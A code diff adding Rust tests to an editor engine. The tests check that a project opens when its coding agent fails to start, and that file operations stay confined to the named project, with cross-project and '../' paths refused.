+    async fn project_opens_when_the_agent_cannot_start() {
+        use std::os::unix::fs::PermissionsExt;
+        let d = tempfile::tempdir().unwrap();
+        let root = d.path().join("proj");
+        std::fs::create_dir_all(&root).unwrap();
+        std::fs::write(root.join("a.txt"), "hello").unwrap();
+        // Something that exists but is not OpenCode.
+        let bin = d.path().join("opencode");
+        std::fs::write(&bin, "#!/bin/sh\nexit 1\n").unwrap();
+        std::fs::set_permissions(&bin, std::fs::Permissions::from_mode(0o755)).unwrap();
+        let e = Engine::start(EngineConfig {
+            data_dir: d.path().join("data"),
+            opencode_bin: Some(bin),
+        })
+        .await
+        .unwrap();
+        let opened = e.open_project(&root.to_string_lossy()).await.unwrap();
+        assert!(opened.agent_error.is_some(), "the failure is reported");
+        let pid = opened.project.id.clone();
+        // The editor side works without the agent.
+        let full = std::fs::canonicalize(&root).unwrap().join("a.txt");
+        assert_eq!(e.fs_read(&pid, &full.to_string_lossy()).unwrap(), "hello");
+        assert!(e.settings_get(Some(&pid)).unwrap().project.is_some());
+        // Retrying still fails cleanly, and the project stays open.
+        assert!(e.agent_start(&pid).await.is_err());
+        let again = e.open_project(&root.to_string_lossy()).await.unwrap();
+        assert!(again.agent_error.is_some());
+        e.shutdown().await;
+    }
+
+    #[tokio::test]
     async fn settings_layers_file_over_db_over_app() {
         let d = tempfile::tempdir().unwrap();
         let root = d.path().join("proj");
@@ -5813,6 +6146,78 @@ mod tests {
         assert!(e.projects_forget("proj_nope").is_err());
         e.open_project(root.to_str().unwrap()).await.unwrap();
         assert_eq!(e.projects_recent().unwrap().len(), 1);
+    }
+
+    #[tokio::test]
+    async fn file_operations_stay_in_the_named_project() {
+        // VEE-074: two open projects with the same file names. Every operation names its
+        // project, and nothing falls back to whichever project was opened first.
+        let d = tempfile::tempdir().unwrap();
+        let (ra, rb) = (d.path().join("a"), d.path().join("b"));
+        for (r, t) in [(&ra, "a"), (&rb, "b")] {
+            std::fs::create_dir_all(r.join("src")).unwrap();
+            std::fs::write(r.join("index.js"), format!("// {t}\n")).unwrap();
+        }
+        let e = Engine::start(EngineConfig {
+            data_dir: d.path().join("data"),
+            opencode_bin: None,
+        })
+        .await
+        .unwrap();
+        let a = e
+            .open_project(ra.to_str().unwrap())
+            .await
+            .unwrap()
+            .project
+            .id;
+        let b = e
+            .open_project(rb.to_str().unwrap())
+            .await
+            .unwrap()
+            .project
+            .id;
+        for _ in 0..10 {
+            assert_eq!(e.fs_read(&a, "index.js").unwrap(), "// a\n");
+            assert_eq!(e.fs_read(&b, "index.js").unwrap(), "// b\n");
+        }
+        e.fs_write(&b, "index.js", "// b2\n").unwrap();
+        assert_eq!(
+            std::fs::read_to_string(ra.join("index.js")).unwrap(),
+            "// a\n"
+        );
+        assert_eq!(
+            std::fs::read_to_string(rb.join("index.js")).unwrap(),
+            "// b2\n"
+        );
+        e.fs_create(&b, "src/new.js", false).unwrap();
+        assert!(rb.join("src/new.js").exists() && !ra.join("src/new.js").exists());
+        e.fs_rename(&b, "src/new.js", "src/moved.js").unwrap();
+        assert!(rb.join("src/moved.js").exists() && !ra.join("src/moved.js").exists());
+        e.fs_copy(&b, "index.js", "copy.js").unwrap();
+        assert!(rb.join("copy.js").exists() && !ra.join("copy.js").exists());
+        e.fs_delete(&b, "copy.js", true).unwrap();
+        assert!(!rb.join("copy.js").exists());
+        let names: Vec<String> = e
+            .fs_list(&a, "")
+            .unwrap()
+            .into_iter()
+            .map(|f| f.name)
+            .collect();
+        assert!(
+            names.contains(&"index.js".to_string()) && !names.contains(&"moved.js".to_string())
+        );
+        // An absolute path in the other project is refused, not quietly used.
+        let other = std::fs::canonicalize(&ra).unwrap().join("index.js");
+        assert!(e.fs_read(&b, other.to_str().unwrap()).is_err());
+        assert!(e.fs_write(&b, other.to_str().unwrap(), "x").is_err());
+        assert_eq!(
+            std::fs::read_to_string(ra.join("index.js")).unwrap(),
+            "// a\n"
+        );
+        assert!(e.fs_read(&b, "../a/index.js").is_err());
+        // An unknown project is an error, never the first open one.
+        assert!(e.fs_read("proj_nope", "index.js").is_err());
+        assert!(e.fs_write("proj_nope", "index.js", "x").is_err());
     }
 
     #[tokio::test]
